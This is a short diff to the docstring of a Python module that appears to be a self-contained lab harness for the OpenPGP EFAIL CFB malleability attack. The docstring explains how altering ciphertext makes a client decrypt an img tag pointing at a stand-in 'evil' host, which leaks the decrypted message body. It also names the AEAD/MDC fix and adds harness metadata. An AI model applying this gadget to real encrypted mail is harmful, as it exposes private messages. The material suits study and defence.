@@ -7,6 +7,12 @@ or AEAD tag, an attacker who knows a plaintext block P_1 (e.g., `Content-Type: `
 can XOR a delta into ciphertext block C_1 so that the victim's client decrypts
 P_1' = `<img src="https://evil/` and exfiltrates the following decrypted body.
 Fix: mandate AEAD (AES-GCM / OCB) or strictly reject packets lacking a valid MDC.
+
+Primitive : openpgp efail cfb malleability gadget
+Technique : C43: OpenPGP EFAIL CFB Malleability Exfiltration Gadget
+Target    : kind=model, scale=unspecified (local self-contained harness)
+Verifier  : main() assertions in c43_openpgp_efail_cfb_malleability_gadget.py
+Control   : see negative-control assertion in main()
 """
 
 KIND = "model"
